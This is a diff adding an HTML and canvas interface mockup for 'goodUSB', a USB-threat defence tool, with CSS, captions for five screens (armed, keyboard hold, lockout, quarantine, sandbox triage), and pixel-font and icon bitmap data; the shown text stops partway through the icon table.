@@ -1,0 +1,1064 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<title>goodUSB · THRESHOLD · interface mockup</title>
+<!--
+  goodUSB design mockup: visual reference for the egui/eframe build. See DESIGN.md.
+  Self-contained, no network requests. Fonts are local Windows faces in their DEFAULT instances only:
+  Segoe UI (static files: 400 and 600 used), Bahnschrift (Regular only), Cascadia Mono (Regular only).
+  Every dither, pixel-font glyph and icon is drawn into <canvas> per device pixel from the same data DESIGN.md lists.
+  Nothing here needs CSS effects egui lacks: no radius, no blur, no box-shadow, no gradients (dotted rules are B2 textures).
+  URL params:  ?frame=A|B|C|D|E  shows one 1280x800 frame at 0,0 (used for the PNGs)    &motion=0 freezes animation
+-->
+<style>
+:root{
+  --ground:#0D0D0B; --panel:#141412; --raised:#1C1B18; --selected:#262520;
+  --rule:#2F2E28; --rule-strong:#4A473E; --control:#77725F;
+  --t1:#ECE8DC; --t2:#B4AF9F; --t3:#9A9483; --t-dis:#5F5B50;
+  --mint:#5FDCA4; --mint-dim:#2B6049; --mint-field:#0E1411;
+  --amber:#FFB224; --amber-dim:#71501A; --amber-field:#17120A;
+  --verm:#FF5233; --verm-dim:#7C2C1D; --verm-field:#1A0D0A;
+  --ash:#9A9483; --ash-dim:#3C3A33; --ash-field:#121211;
+  --on-ink:#0D0D0B; --scrim:#050504; --black:#000000;
+}
+*{box-sizing:border-box;margin:0;padding:0}
+html{background:#070706}
+body{font-family:"Segoe UI",sans-serif;font-weight:400;font-size:13px;line-height:20px;color:var(--t1);padding:48px 0 96px}
+canvas{display:block;image-rendering:pixelated;flex:none}
+::selection{background:var(--t1);color:var(--ground)}
+b,strong{font-weight:600}
+.f-lb{font-family:Bahnschrift,"Segoe UI",sans-serif;font-weight:400;font-stretch:normal;font-variation-settings:normal}
+.f-mo{font-family:"Cascadia Mono",Consolas,monospace;font-weight:400;font-variation-settings:normal}
+
+.page{width:1280px;margin:0 auto}
+.page-h{display:flex;justify-content:space-between;align-items:flex-end;margin-bottom:40px;padding-bottom:16px;border-bottom:1px solid #22211C}
+.page-h h1{font:400 13px/16px Bahnschrift;letter-spacing:.08em;text-transform:uppercase;color:var(--t2)}
+.page-h p{font:400 12px/16px "Segoe UI";color:var(--t3)}
+.page-h a{color:var(--t2)}
+.cap{display:flex;gap:16px;align-items:baseline;margin:0 0 12px}
+.cap b{font:400 13px/16px Bahnschrift;letter-spacing:.08em;color:var(--t1)}
+.cap span{font:400 12px/16px "Segoe UI";color:var(--t3)}
+.frame{position:relative;width:1280px;height:800px;overflow:hidden;background:var(--ground);margin:0 auto 72px;outline:1px solid #1D1C18}
+body.solo{padding:0}
+body.solo .page-h,body.solo .cap,body.solo .sheet{display:none}
+body.solo .frame{margin:0;outline:none}
+.abs{position:absolute}
+
+/* ---------- title bar ---------- */
+.tb{position:absolute;left:0;top:0;width:1280px;height:40px;background:var(--ground)}
+.tb .sub{position:absolute;left:142px;top:12px;font:400 12px/16px "Segoe UI";color:var(--t3)}
+.tb .sub i{font-style:normal;color:var(--t2)}
+.capbtn{position:absolute;top:0;width:46px;height:38px;display:flex;align-items:center;justify-content:center}
+.capbtn.ib{width:40px}
+
+/* ---------- rail ---------- */
+.rail{position:absolute;left:0;top:40px;width:319px;height:760px;background:var(--panel);display:flex;flex-direction:column}
+.vrule{position:absolute;left:319px;top:40px;width:1px;height:760px;background:var(--rule)}
+.status{position:relative;flex:none}
+.status .desc{position:absolute;left:20px;top:68px;width:280px;font:400 13px/18px "Segoe UI";color:var(--t2)}
+.metric em{display:block;font:400 10px/12px Bahnschrift;letter-spacing:.1em;text-transform:uppercase;color:var(--t3);font-style:normal}
+.metric strong{display:block;font:400 20px/24px Bahnschrift;color:var(--t1);margin-top:2px}
+.sw{position:absolute;width:60px;height:28px}
+.sw.on{background:var(--sw-ink)}
+.sw .th{position:absolute;top:4px;left:36px;width:20px;height:20px;background:var(--on-ink)}
+.layers{position:relative;flex:none;height:197px;border-top:1px solid var(--rule)}
+.lh{height:32px;display:flex;align-items:center;gap:10px;padding:0 20px}
+.lh .meta{font:400 11px/16px "Cascadia Mono";color:var(--t3)}
+.svc{margin-left:auto;display:flex;align-items:center;gap:6px;font:400 10px/12px Bahnschrift;letter-spacing:.1em;color:var(--t3);text-transform:uppercase}
+.svc b{font-weight:400}
+.lyr{position:relative;height:40px}
+.lyr.attn{background:var(--raised)}
+.lyr .lsw{position:absolute;left:20px;top:7px}
+.lyr .n1{position:absolute;left:42px;top:4px;display:flex;gap:6px;align-items:center;font:400 12px/16px Bahnschrift;letter-spacing:.06em;color:var(--t1);text-transform:uppercase;white-space:nowrap}
+.lyr .n2{position:absolute;left:42px;top:21px;font:400 11px/14px "Cascadia Mono";color:var(--t3);white-space:nowrap}
+.lyr.dis .n1{color:var(--t3)}
+.adm{font:400 9px/12px Bahnschrift;letter-spacing:.1em;color:var(--t3);border:1px solid var(--rule-strong);padding:0 3px;height:14px;display:inline-flex;align-items:center}
+.tg{position:absolute;right:20px;top:11px;width:36px;height:18px}
+.tg .th{position:absolute;width:12px;height:12px}
+.tg.on{background:var(--tg)} .tg.on .th{left:21px;top:3px;background:var(--on-ink)}
+.tg.off{border:1px solid var(--control)} .tg.off .th{left:2px;top:2px;background:var(--control)}
+.tg.dis{border:1px solid var(--rule-strong)} .tg.dis .th{left:2px;top:2px}
+.devhead{position:relative;flex:none;height:40px;border-top:1px solid var(--rule);border-bottom:1px solid var(--rule)}
+.seg{display:flex;border:1px solid var(--rule-strong);height:22px}
+.seg span{font:400 11px/20px Bahnschrift;letter-spacing:.08em;text-transform:uppercase;color:var(--t3);padding:0 8px;white-space:nowrap}
+.seg span i{font-style:normal;font-family:"Cascadia Mono";letter-spacing:0;color:var(--t3);margin-left:4px}
+.seg span.on{background:var(--raised);color:var(--t1)}
+.devhead .seg{position:absolute;right:16px;top:8px}
+.devlist{position:relative;flex:1;overflow:hidden}
+.grp{height:28px;padding:9px 16px 0;font:400 10px/12px Bahnschrift;letter-spacing:.1em;text-transform:uppercase;color:var(--t3);display:flex;gap:6px}
+.grp i{font-style:normal;color:var(--t2)}
+.row{position:relative;height:56px}
+.row.sel{background:var(--selected)}
+.row.hov{background:var(--raised)}
+.row .plate{position:absolute;left:16px;top:12px;width:32px;height:32px;background:var(--raised);display:flex;align-items:center;justify-content:center}
+.row.sel .plate{background:var(--t1)}
+.row .nm{position:absolute;left:60px;top:9px;width:150px;font:600 13px/18px "Segoe UI";white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+.row .sb{position:absolute;left:60px;top:29px;width:166px;font:400 11px/16px "Cascadia Mono";color:var(--t2);white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+.row .bd{position:absolute;right:16px;top:9px}
+.row .tm{position:absolute;right:16px;top:31px;font:400 11px/16px "Cascadia Mono";color:var(--t3);white-space:nowrap}
+.railfoot{position:relative;flex:none;height:40px;border-top:1px solid var(--rule);display:flex;align-items:center;gap:8px;padding:0 16px;font:400 12px/16px "Segoe UI";color:var(--t3)}
+.railfoot .grow{flex:1}
+
+/* ---------- badges ---------- */
+.bdg{display:flex;align-items:center;height:18px;border:1px solid currentColor;padding:0 6px 0 3px;gap:5px;font:400 11px/16px Bahnschrift;letter-spacing:.08em;text-transform:uppercase;white-space:nowrap}
+.bdg.clean{color:var(--mint)} .bdg.caution,.bdg.settling,.bdg.held{color:var(--amber)}
+.bdg.danger{color:var(--on-ink);background:var(--verm);border-color:var(--verm)}
+.bdg.baseline{color:var(--t3);border-color:var(--rule-strong)}
+.vbig{display:flex;align-items:center;height:40px;border:1px solid currentColor;padding:0 12px 0 7px;gap:9px}
+
+/* ---------- inspector ---------- */
+.insp{position:absolute;left:320px;top:40px;width:960px;height:568px;background:var(--ground)}
+.ihead{position:absolute;left:24px;top:20px;width:912px;height:64px}
+.ihead .plate{position:absolute;left:0;top:0;width:56px;height:56px;background:var(--raised);display:flex;align-items:center;justify-content:center}
+.ihead .nm{position:absolute;left:72px;top:-2px;font:600 22px/28px "Segoe UI";white-space:nowrap}
+.ihead .ln{position:absolute;left:72px;top:28px;font:400 13px/20px "Segoe UI";color:var(--t2);white-space:nowrap}
+.ihead .path{position:absolute;left:72px;top:48px;font:400 12px/16px "Cascadia Mono";color:var(--t3);display:flex;gap:8px;align-items:center;white-space:nowrap}
+.ihead .verdict{position:absolute;right:0;top:0;display:flex;flex-direction:column;align-items:flex-end;gap:6px}
+.ihead .verdict small{font:400 12px/16px "Segoe UI";color:var(--t2)}
+.banner{position:absolute;left:0;top:100px;width:960px;height:56px}
+.banner .in{position:absolute;left:24px;right:24px;top:2px;bottom:0;display:flex;align-items:center;gap:14px}
+.banner p{flex:1;font:400 12px/16px "Segoe UI";color:var(--t2)}
+.banner p b{color:var(--t1)}
+.banner .rt{font:400 11px/16px "Cascadia Mono";color:var(--t2);text-align:right;white-space:nowrap}
+.tabs{position:absolute;left:0;top:100px;width:960px;height:40px;border-bottom:1px solid var(--rule);display:flex;padding:0 10px}
+.tab{position:relative;height:39px;padding:0 14px;display:flex;align-items:center;gap:6px;font:400 13px/16px Bahnschrift;letter-spacing:.02em;color:var(--t2);white-space:nowrap}
+.tab.on{color:var(--t1)}
+.tab.on::after{content:"";position:absolute;left:14px;right:14px;bottom:-1px;height:2px;background:var(--t1)}
+.tab i{font:400 11px/16px "Cascadia Mono";font-style:normal;color:var(--t3)}
+.tabs .acts{margin-left:auto;display:flex;gap:4px;align-items:center}
+.icontent{position:absolute;left:0;top:141px;width:960px;height:427px;overflow:hidden}
+.col{position:absolute;top:20px;width:444px}
+.col.l{left:24px} .col.r{left:492px}
+.sbar{position:absolute;right:4px;top:12px;width:4px;height:150px;background:var(--rule-strong)}
+.sec{display:flex;align-items:center;gap:10px;height:16px;margin:0 0 8px}
+.sec .lead{flex:1;height:1px;background-image:repeating-linear-gradient(90deg,var(--rule-strong) 0 1px,transparent 1px 2px)}
+.sec .note{font:400 12px/16px "Segoe UI";color:var(--t3);display:flex;gap:6px;align-items:center;white-space:nowrap}
+.gap{height:20px} .gap.s{height:12px}
+.rsn{display:flex;align-items:center;height:26px;gap:10px}
+.rsn .tx{flex:1;font:400 13px/18px "Segoe UI";white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+.rsn .ev{font:400 12px/16px "Cascadia Mono";color:var(--t2);white-space:nowrap}
+.kv{display:flex;align-items:center;height:24px;position:relative;background-image:repeating-linear-gradient(90deg,var(--rule) 0 1px,transparent 1px 2px);background-size:100% 1px;background-repeat:no-repeat;background-position:0 100%}
+.kv .k{width:132px;flex:none;font:400 12px/16px "Segoe UI";color:var(--t3)}
+.kv .v{font:400 12px/16px "Cascadia Mono";color:var(--t1);white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+.kv .a{font:400 12px/16px "Segoe UI";color:var(--t2);margin-left:10px;white-space:nowrap}
+.kv.hov{background-color:var(--raised);margin:0 -8px;padding:0 8px}
+.kv .cp{position:absolute;right:4px;top:6px}
+.chips{display:flex;flex-wrap:wrap;gap:6px}
+.chip{display:flex;align-items:center;gap:7px;height:26px;padding:0 9px 0 7px;border:1px solid var(--rule-strong)}
+.chip b{font:400 11px/16px Bahnschrift;letter-spacing:.08em;text-transform:uppercase;color:var(--t1)}
+.chip s{font:400 11px/16px "Cascadia Mono";text-decoration:none;color:var(--t3)}
+.chip.risk{border-color:var(--verm)} .chip.risk b{color:var(--verm)}
+.chip.pend{border-color:var(--rule)}
+.tree .tr{position:relative;height:22px;display:flex;align-items:center;gap:8px;white-space:nowrap}
+.tree .tag{font:400 10px/14px Bahnschrift;letter-spacing:.08em;color:var(--t2);border:1px solid var(--rule-strong);padding:0 4px;height:16px;flex:none}
+.tree .tag.risk{color:var(--verm);border-color:var(--verm)}
+.tree .d{font:400 12px/16px "Cascadia Mono";color:var(--t1)}
+.tree .d em{font-style:normal;color:var(--t3)}
+.tree .d.risk{color:var(--verm)}
+.tree .vl{position:absolute;top:0;bottom:0;border-left:1px solid var(--rule-strong)}
+.tree .el{position:absolute;top:0;height:11px;width:9px;border-left:1px solid var(--rule-strong);border-bottom:1px solid var(--rule-strong)}
+.tree .el.cont::after{content:"";position:absolute;left:-1px;top:11px;height:11px;border-left:1px solid var(--rule-strong)}
+.hex .hl{display:flex;height:18px;align-items:center;gap:12px;white-space:nowrap}
+.hex .hl em{width:30px;flex:none;font:400 10px/12px Bahnschrift;letter-spacing:.08em;color:var(--t3);font-style:normal}
+.hex .hl span{font:400 12px/16px "Cascadia Mono";color:var(--t2);letter-spacing:.02em}
+.hex .hl span b{font-weight:400;color:var(--t1)}
+.hex .hl span u{text-decoration:none;color:var(--on-ink);background:var(--verm)}
+.hex .hl s{text-decoration:none;font:400 11px/16px "Segoe UI";color:var(--t3);margin-left:auto}
+
+/* ---------- buttons ---------- */
+.btn{display:inline-flex;align-items:center;justify-content:center;gap:8px;height:32px;padding:0 14px;font:400 13px/16px Bahnschrift;letter-spacing:.02em;white-space:nowrap;position:relative}
+.btn.pri{background:var(--t1);color:var(--ground)}
+.btn.sec2{border:1px solid var(--control);color:var(--t1)}
+.btn.ghost{color:var(--t2);padding:0 10px}
+.btn.sm{height:28px;padding:0 10px;font-size:12px}
+.btn.big{height:40px;padding:0 18px}
+.btn.hold{border:1px solid var(--t1);color:var(--t1);height:40px;padding:0 16px;overflow:hidden}
+.btn.hold.k{border-color:var(--verm);color:var(--verm)}
+.btn.hold canvas.fill{position:absolute;left:0;top:0}
+.btn.hold span,.btn.hold canvas.ic{position:relative}
+.btn.hold .hp{display:inline-flex;align-items:center;gap:8px;height:24px;padding:0 6px}
+.btn .tag{font:400 9px/12px Bahnschrift;letter-spacing:.1em;border:1px solid currentColor;padding:0 3px;position:relative}
+.btn.focus{outline:2px solid var(--t1);outline-offset:2px}
+
+/* ---------- dock ---------- */
+.dock{position:absolute;left:320px;top:608px;width:960px;height:192px;background:var(--panel);border-top:1px solid var(--rule)}
+.dock.c{top:768px;height:32px}
+.dock .tl{position:absolute;left:0;top:0;width:575px;height:191px}
+.dock .ks{position:absolute;left:576px;top:0;width:384px;height:191px;border-left:1px solid var(--rule)}
+.dh{position:absolute;left:24px;top:0;right:16px;height:40px;display:flex;align-items:center;gap:10px}
+.dock.c .dh{height:31px}
+.dh .meta{font:400 11px/16px "Cascadia Mono";color:var(--t3);white-space:nowrap}
+.dh .grow{flex:1}
+.ev-rows{position:absolute;left:0;top:40px;right:0}
+.evr{display:flex;align-items:center;height:28px;padding:0 16px 0 24px;gap:12px}
+.evr.hl{background:var(--raised)}
+.evr .t{width:84px;flex:none;font:400 11px/16px "Cascadia Mono";color:var(--t3)}
+.evr .ti{width:196px;flex:none;font:400 12px/16px "Segoe UI";color:var(--t1);white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+.evr .dt{flex:1;font:400 11px/16px "Cascadia Mono";color:var(--t2);white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+.strip{position:relative;height:44px;background:var(--ground);border:1px solid var(--rule);overflow:hidden;display:flex;align-items:center;justify-content:flex-start;padding:0 10px;white-space:nowrap}
+.strip .txt{font:400 14px/20px "Cascadia Mono";color:var(--t1);display:flex;align-items:center;gap:2px}
+.kt{display:inline-flex;align-items:center;height:18px;padding:0 4px;border:1px solid var(--control);font:400 10px/14px Bahnschrift;letter-spacing:.06em;color:var(--t2);margin:0 3px}
+.rep{font:400 11px/16px "Cascadia Mono";color:var(--t3);margin-right:4px}
+.ks .body{position:absolute;left:20px;right:20px;top:40px}
+.ks .stats{font:400 11px/16px "Cascadia Mono";color:var(--t2);margin-top:8px;white-space:nowrap}
+.ks .stats i{font-style:normal;color:var(--mint)}
+
+/* ---------- toast ---------- */
+.toast{position:absolute;width:360px;background:var(--panel);border:1px solid var(--rule-strong)}
+.toast .in{padding:12px 16px 12px}
+.toast h4{display:flex;align-items:center;gap:8px;font:600 14px/20px "Segoe UI"}
+.toast p{font:400 12px/18px "Segoe UI";color:var(--t2);margin:4px 0 10px 20px}
+.toast .acts{display:flex;gap:4px;margin-left:10px}
+
+/* ---------- decide bar (quarantine) ---------- */
+.decide{position:absolute;left:0;bottom:0;width:960px;height:104px;border-top:1px solid var(--rule);background:var(--panel)}
+.decide .r1{position:absolute;left:24px;right:24px;top:16px;height:20px;display:flex;align-items:center;gap:12px}
+.decide .r1 p{font:400 13px/18px "Segoe UI";color:var(--t2)}
+.decide .r1 p b{color:var(--t1)}
+.decide .r1 .kw{margin-left:auto;display:flex;align-items:center;gap:8px;font:400 12px/16px "Segoe UI";color:var(--verm);white-space:nowrap}
+.decide .r2{position:absolute;left:24px;right:24px;top:48px;display:flex;gap:8px;align-items:center}
+.decide .r2 .sp{flex:1}
+
+/* ---------- sandbox triage ---------- */
+.tbar{position:absolute;left:24px;top:212px;width:912px;height:32px;display:flex;align-items:center;gap:8px}
+.tbar .sp{flex:1}
+.ftb{position:absolute;left:24px;top:256px;width:600px}
+.fh,.fr{display:grid;grid-template-columns:28px 22px 200px 188px 92px 70px;align-items:center;height:28px}
+.fh{height:28px;font:400 10px/12px Bahnschrift;letter-spacing:.1em;color:var(--t3);text-transform:uppercase;border-bottom:1px solid var(--rule)}
+.fh span:last-child,.fr .fs{text-align:right}
+.fr{background-image:repeating-linear-gradient(90deg,var(--rule) 0 1px,transparent 1px 2px);background-size:100% 1px;background-repeat:no-repeat;background-position:0 100%}
+.fr.sel{background-color:var(--selected)}
+.fr .fn{font:400 12px/16px "Cascadia Mono";color:var(--t1);white-space:nowrap;overflow:hidden;text-overflow:ellipsis;padding-right:8px;display:flex;align-items:center}
+.fr .fn .kt{height:16px;font-size:9px;margin:0 1px;border-color:var(--verm);color:var(--verm)}
+.fr .ff{display:flex;gap:4px;overflow:hidden}
+.fr .ft{font:400 11px/16px "Segoe UI";color:var(--t2);white-space:nowrap}
+.fr .fs{font:400 11px/16px "Cascadia Mono";color:var(--t2)}
+.fl{display:inline-flex;height:16px;align-items:center;padding:0 4px;border:1px solid currentColor;font:400 10px/12px Bahnschrift;letter-spacing:.06em;white-space:nowrap}
+.fl.d{color:var(--verm)} .fl.c{color:var(--amber)} .fl.i{color:var(--t3);border-color:var(--rule-strong)}
+.cb{width:14px;height:14px;border:1px solid var(--control);display:flex;align-items:center;justify-content:center}
+.cb.on{background:var(--t1);border-color:var(--t1)}
+.cb.dis{border-color:var(--rule-strong)}
+.fnote{position:absolute;left:24px;top:696px;width:600px;display:flex;gap:8px;align-items:center;font:400 12px/16px "Segoe UI";color:var(--t3)}
+.fdet{position:absolute;left:648px;top:256px;width:288px;height:452px;border-left:1px solid var(--rule);padding-left:24px}
+.fdet .fnm{font:400 13px/18px "Cascadia Mono";color:var(--t1);margin:10px 0 8px;word-break:break-all}
+.fdet h5{font:600 13px/18px "Segoe UI";margin:10px 0 4px}
+.fdet .lbl{font:400 10px/12px Bahnschrift;letter-spacing:.1em;color:var(--t3);text-transform:uppercase;margin:14px 0 4px}
+.fdet .mono{font:400 11px/16px "Cascadia Mono";color:var(--t1);overflow-wrap:anywhere}
+.fdet .mono em{font-style:normal;color:var(--t3)}
+
+/* ---------- takeover ---------- */
+.tk{position:absolute;background:#110A08;border:2px solid var(--verm)}
+.tk .plate{position:absolute;top:8px;height:28px;background:var(--verm);display:flex;align-items:center;padding:0 12px;gap:10px;color:var(--on-ink)}
+.tk .lead{font:400 15px/22px "Segoe UI";color:var(--t1)}
+.tk .lbl{font:400 11px/14px Bahnschrift;letter-spacing:.1em;text-transform:uppercase;color:var(--t2);display:flex;gap:8px;align-items:center}
+.tk .strip{height:56px;background:#080504;border-color:#3A1A13}
+.tk .strip .txt{font-size:20px;line-height:28px}
+.tk .kt{height:22px;font-size:11px;padding:0 5px}
+.tk .foot{position:absolute;left:0;right:0;bottom:0;height:68px;border-top:1px solid #3A1A13;display:flex;align-items:center;padding:0 40px;gap:12px}
+.tk .foot p{flex:1;font:400 13px/18px "Segoe UI";color:var(--t2)}
+.tk .foot b{color:var(--t1)}
+
+/* ---------- sheet ---------- */
+.sheet{width:1280px;margin:0 auto;background:var(--ground);outline:1px solid #1D1C18;padding:40px;position:relative}
+.sheet h2{font:400 12px/16px Bahnschrift;letter-spacing:.1em;text-transform:uppercase;color:var(--t2);margin:0 0 16px}
+.sheet section{margin-bottom:40px}
+.sw-grid{display:grid;grid-template-columns:repeat(6,1fr);gap:12px}
+.tokn{border:1px solid var(--rule)}
+.tokn .chip2{height:44px}
+.tokn div{padding:6px 8px;font:400 11px/15px "Cascadia Mono";color:var(--t2)}
+.tokn div b{display:block;font:400 11px/15px Bahnschrift;letter-spacing:.06em;color:var(--t1)}
+.pat-grid{display:grid;grid-template-columns:repeat(6,1fr);gap:16px}
+.pat canvas{width:100%;height:64px}
+.pat div{font:400 11px/15px "Cascadia Mono";color:var(--t2);margin-top:6px}
+.pat div b{font:400 11px/15px Bahnschrift;letter-spacing:.06em;color:var(--t1);display:block}
+.icons{display:flex;flex-wrap:wrap;gap:18px}
+.icons figure{display:flex;flex-direction:column;align-items:center;gap:6px;width:64px}
+.icons figcaption{font:400 10px/12px "Cascadia Mono";color:var(--t3)}
+.typerow{display:flex;align-items:baseline;gap:24px;padding:10px 0;border-bottom:1px solid var(--rule)}
+.typerow code{width:240px;flex:none;font:400 11px/15px "Cascadia Mono";color:var(--t3)}
+.ctl-row{display:flex;gap:28px;align-items:center;flex-wrap:wrap}
+.ctl-row figure{display:flex;flex-direction:column;gap:8px;align-items:flex-start}
+.ctl-row figcaption{font:400 10px/12px "Cascadia Mono";color:var(--t3)}
+</style>
+</head>
+<body>
+<div class="page">
+  <div class="page-h">
+    <div><h1>goodUSB · Threshold · interface mockup</h1></div>
+    <p>Dither is real: Bayer matrices drawn per device pixel. <a href="?motion=0">Freeze motion</a> · <a href="?">Play motion</a> · Frames: <a href="?frame=A">A</a> <a href="?frame=B">B</a> <a href="?frame=C">C</a> <a href="?frame=D">D</a> <a href="?frame=E">E</a></p>
+  </div>
+  <div class="cap"><b>A · ARMED</b><span>All four layers on, service running. The flash drive from shield_log.jsonl was allowed read-only; the keyboard hold that followed just ended clean.</span></div>
+  <div class="frame" id="A"></div>
+  <div class="cap"><b>B · HOLDING</b><span>Keyboard Shield only (no admin service). 4 s after a new device arrived: keyboard paused, 11 s left, verdict pending, held keys decoded live.</span></div>
+  <div class="frame" id="B"></div>
+  <div class="cap"><b>C · LOCKED / takeover</b><span>Keyboard Shield only. A new keyboard (16D0:0753, Digispark-like) tripped R1. No mouse unlock: unplug it, or type the 6-digit code on it. Windows locks at 0:00.</span></div>
+  <div class="frame" id="C"></div>
+  <div class="cap"><b>D · HELD / quarantine</b><span>Quarantine Gate on. A "flash drive" that also declares a boot keyboard is held with no drivers. Descriptors read from the hub; five decisions, keyboard-enabling ones need a 3 s hold.</span></div>
+  <div class="frame" id="D"></div>
+  <div class="cap"><b>E · SANDBOX / file triage</b><span>A drive sent to the Sandbox Reader. Files listed from a read-only parser in a WSL2 VM; flags by magic bytes and names. Nothing is opened or executed.</span></div>
+  <div class="frame" id="E"></div>
+  <div class="cap"><b>SYSTEM SHEET</b><span>Tokens, type, the 5×7 pixel face, glyphs, controls and dither patterns, all rendered from the data the spec defines.</span></div>
+  <div class="sheet" id="S"></div>
+</div>
+
+<script>
+/* =====================================================================
+   DATA: 5x7 pixel face "THRESHOLD 5x7", 12x12 glyphs  (mirrors DESIGN.md)
+   ===================================================================== */
+const FONT={
+A:[".###.","#...#","#...#","#####","#...#","#...#","#...#"],
+B:["####.","#...#","#...#","####.","#...#","#...#","####."],
+C:[".###.","#...#","#....","#....","#....","#...#",".###."],
+D:["####.","#...#","#...#","#...#","#...#","#...#","####."],
+E:["#####","#....","#....","####.","#....","#....","#####"],
+F:["#####","#....","#....","####.","#....","#....","#...."],
+G:[".###.","#...#","#....","#.###","#...#","#...#",".###."],
+H:["#...#","#...#","#...#","#####","#...#","#...#","#...#"],
+I:[".###.","..#..","..#..","..#..","..#..","..#..",".###."],
+J:["..###","...#.","...#.","...#.","...#.","#..#.",".##.."],
+K:["#...#","#..#.","#.#..","##...","#.#..","#..#.","#...#"],
+L:["#....","#....","#....","#....","#....","#....","#####"],
+M:["#...#","##.##","#.#.#","#.#.#","#...#","#...#","#...#"],
+N:["#...#","#...#","##..#","#.#.#","#..##","#...#","#...#"],
+O:[".###.","#...#","#...#","#...#","#...#","#...#",".###."],
+P:["####.","#...#","#...#","####.","#....","#....","#...."],
+Q:[".###.","#...#","#...#","#...#","#.#.#","#..#.",".##.#"],
+R:["####.","#...#","#...#","####.","#.#..","#..#.","#...#"],
+S:[".####","#....","#....",".###.","....#","....#","####."],
+T:["#####","..#..","..#..","..#..","..#..","..#..","..#.."],
+U:["#...#","#...#","#...#","#...#","#...#","#...#",".###."],
+V:["#...#","#...#","#...#","#...#","#...#",".#.#.","..#.."],
+W:["#...#","#...#","#...#","#.#.#","#.#.#","#.#.#",".#.#."],
+X:["#...#","#...#",".#.#.","..#..",".#.#.","#...#","#...#"],
+Y:["#...#","#...#",".#.#.","..#..","..#..","..#..","..#.."],
+Z:["#####","....#","...#.","..#..",".#...","#....","#####"],
+"0":[".###.","#...#","#..##","#.#.#","##..#","#...#",".###."],
+"1":["..#..",".##..","..#..","..#..","..#..","..#..",".###."],
+"2":[".###.","#...#","....#","...#.","..#..",".#...","#####"],
+"3":["#####","...#.","..#..","...#.","....#","#...#",".###."],
+"4":["...#.","..##.",".#.#.","#..#.","#####","...#.","...#."],
+"5":["#####","#....","####.","....#","....#","#...#",".###."],
+"6":["..##.",".#...","#....","####.","#...#","#...#",".###."],
+"7":["#####","....#","...#.","..#..",".#...",".#...",".#..."],
+"8":[".###.","#...#","#...#",".###.","#...#","#...#",".###."],
+"9":[".###.","#...#","#...#",".####","....#","...#.",".##.."],
+":":[".","#","#",".","#","#","."],
+"-":["....","....","....","####","....","....","...."],
+".":[".",".",".",".",".",".","#"],
+"/":["....#","....#","...#.","..#..",".#...","#....","#...."],
+"%":["##..#","##..#","...#.","..#..",".#...","#..##","#..##"],
+"+":[".....","..#..","..#..","#####","..#..","..#..","....."],
+"!":["#","#","#","#","#",".","#"],
+"?":[".###.","#...#","....#","...#.","..#..",".....","..#.."],
+" ":["...","...","...","...","...","...","..."],
+"·":[".",".",".","#",".",".","."],
+"'":["#","#",".",".",".",".","."],
+"(":["..#",".#.","#..","#..","#..",".#.","..#"],
+")":["#..",".#.","..#","..#","..#",".#.","#.."],
+"<":["...#","..#.",".#..","#...",".#..","..#.","...#"],
+">":["#...",".#..","..#.","...#","..#.",".#..","#..."],
+"=":[".....",".....","#####",".....","#####",".....","....."],
+"_":[".....",".....",".....",".....",".....",".....","#####"],
+"#":[".#.#.",".#.#.","#####",".#.#.","#####",".#.#.",".#.#."],
+"×":[".....","#...#",".#.#.","..#..",".#.#.","#...#","....."]
+};
+/* glyphs: '#' = ink, '+' = fill pixel (drawn through a dither threshold), '.' = empty */
+const ICON={
+shield:[".##########.",".#++++++++#.",".#++++++++#.",".#++++++++#.",".#++++++++#.",".#++++++++#.",".#++++++++#.","..#++++++#..","..#++++++#..","...#++++#...","....#++#....",".....##....."],
+usb:["....####....","....#..#....","....#..#....","...######...","...#....#...","...#....#...","...#....#...","...#.##.#...","...#....#...","...#....#...","...#....#...","...######..."],
+keyboard:["............","............","############","#..........#","#.##.##.##.#","#..........#","#.##.##.##.#","#..........#","#..######..#","#..........#","############","............"],
+mouse:["....#####...","...#..#..#..","...#..#..#..","...#..#..#..","...#######..","...#.....#..","...#.....#..","...#.....#..","...#.....#..","...#.....#..","....#...#...",".....###...."],
+network:["....####....","....#..#....","....####....",".....##.....",".....##.....",".##########.",".#........#.",".#........#.","###......###","#.#......#.#","###......###","............"],
+serial:["............","............","............","###########.","#.........#.","#.#.#.#.#.#.",".#.......#..",".#.#.#.#.#..","..#######...","............","............","............"],
+disk:["............","............","############","#..........#","#..........#","############","#..........#","#.......##.#","#..........#","############","............","............"],
+volume:["............",".##########.","#..........#","#...####...#","#..#....#..#","#..#.##.#..#","#..#....#..#","#...####...#","#..........#",".##########.","............","............"],
+cdrom:["....####....","..##....##..",".#........#.",".#........#.","#....##....#","#...#..#...#","#...#..#...#","#....##....#",".#........#.",".#........#.","..##....##..","....####...."],
+camera:["............","...######...","..#......#..",".#...##...#.",".#..#..#..#.",".#..#..#..#.",".#...##...#.","..#......#..","...######...",".....##.....","...######...","............"],
+chip:["............","............","...#.#.#.#..","..########..","..#......#..","###......###","..#......#..","###......###","..#......#..","..########..","...#.#.#.#..","............"],
+hub:[".....##.....",".....##.....",".....##.....",".##########.",".#...##...#.",".#...##...#.","###.####.###","###.####.###","............","............","............","............"],
+check:["............","............","............","..........##",".........##.",".##.....##..","..##...##...","...##.##....","....###.....",".....#......","............","............"],
+info:["............","############","#..........#","#....##....#","#..........#","#....##....#","#....##....#","#....##....#","#..........#","############","............","............"],
+warn:[".....##.....",".....##.....","....#..#....","....#..#....","...#.##.#...","...#.##.#...","..#..##..#..","..#......#..",".#...##...#.",".#........#.","############","............"],
+danger:["............",".##......##.","..##....##..","...##..##...","....####....",".....##.....","....####....","...##..##...","..##....##..",".##......##.","............","............"],
+pending:["............",".##########.",".#++++++++#.",".#++++++++#.",".#++++++++#.",".#++++++++#.",".#++++++++#.",".#++++++++#.",".#++++++++#.",".##########.","............","............"],
+copy:["....########","....#......#","....#......#","########...#","#......#...#","#......#...#","#......#...#","#......#####","#......#....","#......#....","########....","............"],
+folder:["............",".####.......","#....######.","#..........#","############","#..........#","#..........#","#..........#","#..........#","#..........#","############","............"],
+sliders:["............","..##........","############","..##........","............",".......##...","############",".......##...","............","....##......","############","....##......"],
